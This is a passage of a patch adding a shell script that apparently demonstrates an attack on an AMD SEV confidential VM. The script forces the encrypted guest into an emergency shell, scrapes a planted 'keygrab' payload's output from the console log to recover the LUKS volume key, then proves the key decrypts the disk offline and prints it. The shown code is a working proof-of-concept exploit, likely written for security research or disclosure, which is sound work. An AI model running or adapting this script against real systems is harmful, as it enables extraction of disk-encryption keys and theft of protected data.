++  RECOVERED_HEX=$(sed 's/\x1b\[[0-9;]*[A-Za-z]//g' "$LOG/corrupt-boot.log" | tr -d '\000\r' \
++    | grep -ao 'keygrab: key=[0-9a-f]\{128\}' | tail -1 | sed 's/.*key=//') || true
++  [ -n "$RECOVERED_HEX" ] || { echo "   no key recovered from the shell"; exit 1; }
++  printf 'poweroff -f\n' | nc -U -q1 "$sock" >/dev/null 2>&1 || true
++  for _ in $(seq 1 15); do pgrep -f "qemu-system.*guest.qcow2" >/dev/null || break; sleep 2; done
++  pkill -f "qemu-system.*guest.qcow2" 2>/dev/null || true
++  sleep 2
++  say "   what the attacker saw in the emergency shell:"
++  sed 's/\x1b\[[0-9;]*[A-Za-z]//g' "$LOG/corrupt-boot.log" | tr -d '\000' \
++    | grep -aE "cryptsetup: luks-rootfs|Gave up|ALERT|BusyBox|Invalid argument|plaintext_read|:64:logon|keygrab: (skcipher|crypt_half|tweak_half|key=)" | head -18
++}
++
++
++check_magic() {
++  [ "$(sudo dd if="/dev/mapper/$1" bs=1 skip=$((262144*512+56)) count=2 status=none 2>/dev/null | od -An -tx1 | tr -d ' \n')" = "53ef" ]
++}
++
++verify_volume_key() {
++  say "Step 4/4 - verify the recovered key opens LUKS offline"
++  local nbd mk
++  nbd=$(nbd_attach "$IMG")
++  wait_blk "${nbd}p3" 30 || { echo "   partition ${nbd}p3 missing"; exit 1; }
++  sudo cryptsetup close recovered 2>/dev/null || true
++  mk=$(printf '%s' "$PASS" | sudo cryptsetup luksDump --dump-volume-key --key-file - "${nbd}p3" 2>/dev/null \
++       | awk '/MK dump:/{p=1; sub(/^[^:]*:[[:space:]]*/, "")} p{for(i=1;i<=NF;i++) if ($i ~ /^[0-9a-f][0-9a-f]$/) printf "%s", $i}') || true
++  printf '%s' "$RECOVERED_HEX" | xxd -r -p > "$LOG/volume-key.bin"
++  if sudo cryptsetup open --type luks2 --volume-key-file "$LOG/volume-key.bin" "${nbd}p3" recovered 2>/dev/null \
++     && check_magic recovered; then
++    echo "   VOLUME KEY RECOVERED: $RECOVERED_HEX"
++    if [ -n "$mk" ] && [ "$mk" = "$RECOVERED_HEX" ]; then
++      echo "   -> MATCHES the LUKS master key (luksDump)"
++    fi
++    sudo cryptsetup close recovered
++    sudo qemu-nbd -d "$nbd"
++    return 0
++  fi
++  sudo cryptsetup close recovered 2>/dev/null || true
++  sudo qemu-nbd -d "$nbd"
++  echo "   VERIFICATION FAILED"
++  exit 1
++}
++
++[ "$EUID" = 0 ] && { echo "run as non-root (sudo is used where needed)"; exit 1; }
++for b in qemu-system-x86_64 qemu-nbd qemu-img cryptsetup e2fsck nc xxd od gcc dumpe2fs; do
++  command -v "$b" >/dev/null || { echo "missing: $b"; exit 1; }
++done
++
++[ -c /dev/sev ] || { echo "/dev/sev missing"; exit 1; }
++[ -f "$IMG" ] || { echo "missing $IMG - run ./build.sh first"; exit 1; }
++[ -f "$SEV_OVMF" ] || { echo "missing $SEV_OVMF"; exit 1; }
++[ -n "$ID_BLOCK" ] && [ -n "$ID_AUTH" ] || { echo "missing id-block.bin / id-auth.bin"; exit 1; }
++
++corrupt
++plant_payload
++observe_rescue
++verify_volume_key
++
++say "DONE - see logs/ for full console captures"
+-- 
+2.55.0
+
